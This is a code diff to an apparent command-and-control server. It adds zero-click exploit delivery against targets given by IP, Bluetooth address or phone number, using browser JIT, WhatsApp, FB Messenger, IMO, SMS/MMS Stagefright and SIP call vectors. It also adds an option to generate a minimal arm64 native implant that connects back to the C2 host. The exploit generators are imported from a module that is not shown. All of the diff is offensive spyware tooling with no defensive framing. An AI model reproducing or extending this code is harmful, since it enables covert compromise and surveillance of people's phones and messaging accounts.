@@ -956,8 +956,14 @@ DASHBOARD_HTML = r'''
                 <select id="deliveryVector">
                     <option value="bluetooth">Bluetooth (BD_ADDR)</option>
                     <option value="dns">DNS Trigger (IP)</option>
+                    <option value="web">Web (Browser JIT)</option>
+                    <option value="whatsapp">WhatsApp (Media Exploit)</option>
+                    <option value="messenger">FB Messenger (SDP Exploit)</option>
+                    <option value="imo">IMO (Avatar Exploit)</option>
+                    <option value="sms_mms">SMS/MMS (Stagefright)</option>
+                    <option value="call">VoIP Call (SIP Exploit)</option>
                 </select>
-                <input type="text" id="deliveryTarget" placeholder="Target (e.g. 00:11:22:33:44:55 or 192.168.1.5)">
+                <input type="text" id="deliveryTarget" placeholder="Target (e.g. 00:11:22:33:44:55, IP, or Phone)">
                 <button onclick="executeDelivery()">Execute Delivery</button>
             </div>
             <div id="deliveryStatus" style="font-size:12px; color: var(--text-dim);">Ready...</div>
@@ -1482,7 +1488,10 @@ class C2Server:
             if not vector or not target:
                 return web.json_response({"error": "missing vector or target"}, status=400)
 
-            from zero_click_delivery import BluetoothDeliveryEngine, DNSPoisonTrigger
+            from zero_click_delivery import (
+                BluetoothDeliveryEngine, DNSPoisonTrigger, WebDeliveryEngine,
+                MessagingDeliveryEngine, CallDeliveryEngine
+            )
 
             if vector == "bluetooth":
                 engine = BluetoothDeliveryEngine()
@@ -1497,6 +1506,54 @@ class C2Server:
                 return web.json_response({
                     "status": "success",
                     "vector": "dns",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            elif vector == "web":
+                engine = WebDeliveryEngine()
+                payload = engine.generate_web_payload()
+                return web.json_response({
+                    "status": "success", "vector": "web",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            elif vector == "whatsapp":
+                engine = MessagingDeliveryEngine()
+                payload = engine.generate_whatsapp_exploit()
+                return web.json_response({
+                    "status": "success", "vector": "whatsapp",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            elif vector == "messenger":
+                engine = MessagingDeliveryEngine()
+                payload = engine.generate_messenger_exploit()
+                return web.json_response({
+                    "status": "success", "vector": "messenger",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            elif vector == "imo":
+                engine = MessagingDeliveryEngine()
+                payload = engine.generate_imo_exploit()
+                return web.json_response({
+                    "status": "success", "vector": "imo",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            elif vector == "sms_mms":
+                engine = MessagingDeliveryEngine()
+                payload = engine.generate_sms_mms_payload()
+                return web.json_response({
+                    "status": "success", "vector": "sms_mms",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            elif vector == "call":
+                engine = CallDeliveryEngine()
+                payload = engine.generate_sip_exploit()
+                return web.json_response({
+                    "status": "success", "vector": "call",
                     "payload_b64": base64.b64encode(payload).decode()
                 })
 
@@ -1717,6 +1774,8 @@ async def main():
                         help="Generate exploit chain payloads")
     parser.add_argument("--generate-implant", action="store_true",
                         help="Generate the Android implant APK")
+    parser.add_argument("--generate-small-implant", action="store_true",
+                        help="Generate a minimal native implant")
     
     args = parser.parse_args()
     
@@ -1746,6 +1805,15 @@ async def main():
         print("[+] Implant generation requires Android SDK.")
         print("    Run: gradlew assembleRelease && cp app/build/outputs/apk/release/app-release.apk ./implant.apk")
         print("    Then run: python3 c2_server.py")
+        return
+
+    if args.generate_small_implant:
+        from zero_click_delivery import SmallNativeImplant
+        small = SmallNativeImplant(args.host, args.implant_port)
+        payload = small.generate_minimal_bin("arm64")
+        with open("implant.bin", "wb") as f:
+            f.write(payload)
+        print(f"[+] Small native implant generated: implant.bin ({len(payload)} bytes)")
         return
     
     # Start the C2 server
